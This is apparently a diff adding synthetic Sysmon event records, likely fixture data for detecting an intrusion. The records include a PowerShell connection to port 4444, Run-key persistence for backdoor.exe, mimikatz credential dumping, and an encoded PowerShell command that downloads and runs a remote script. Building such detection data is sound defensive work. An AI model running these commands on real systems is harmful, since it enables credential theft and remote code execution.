@@ -61,5 +61,82 @@
     "User": "attacker",
     "TargetObject": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\WindowsUpdate",
     "Details": "C:\\Users\\Public\\backdoor.exe"
+  },
+  {
+    "EventID": "3",
+    "TimeCreated": "2026-06-25T08:41:34.467145",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ProcessId": "1911",
+    "SourceIp": "192.168.1.50",
+    "SourcePort": "57684",
+    "DestinationIp": "185.220.101.0",
+    "DestinationPort": "4444"
+  },
+  {
+    "EventID": "3",
+    "TimeCreated": "2026-06-25T08:41:44.297455",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "Image": "C:\\Windows\\System32\\wmic.exe",
+    "ProcessId": "5223",
+    "SourceIp": "192.168.1.50",
+    "DestinationIp": "192.168.1.200",
+    "DestinationPort": "135"
+  },
+  {
+    "EventID": "13",
+    "TimeCreated": "2026-06-25T08:42:15.725997",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "TargetObject": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\WindowsUpdate",
+    "Details": "C:\\Users\\Public\\backdoor.exe"
+  },
+  {
+    "EventID": "13",
+    "TimeCreated": "2026-06-25T08:42:29.070394",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "TargetObject": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\WindowsUpdate",
+    "Details": "C:\\Users\\Public\\backdoor.exe"
+  },
+  {
+    "EventID": "1",
+    "TimeCreated": "2026-06-25T08:42:35.012690",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "Image": "C:\\Temp\\mimikatz.exe",
+    "ProcessId": "3226",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "mimikatz.exe sekurlsa::logonpasswords exit"
+  },
+  {
+    "EventID": "13",
+    "TimeCreated": "2026-06-25T08:52:28.282428",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "TargetObject": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\WindowsUpdate",
+    "Details": "C:\\Users\\Public\\backdoor.exe"
+  },
+  {
+    "EventID": "1",
+    "TimeCreated": "2026-06-25T08:52:40.773013",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "Image": "C:\\Temp\\mimikatz.exe",
+    "ProcessId": "1339",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "mimikatz.exe sekurlsa::logonpasswords exit"
+  },
+  {
+    "EventID": "1",
+    "TimeCreated": "2026-06-25T08:53:26.079289",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ProcessId": "5799",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADIALgAxADYAOAAuADEALgAxAC8AcABhAHkAbABvAGEAZAAuAHAAcwAxACcAKQA="
   }
 ]
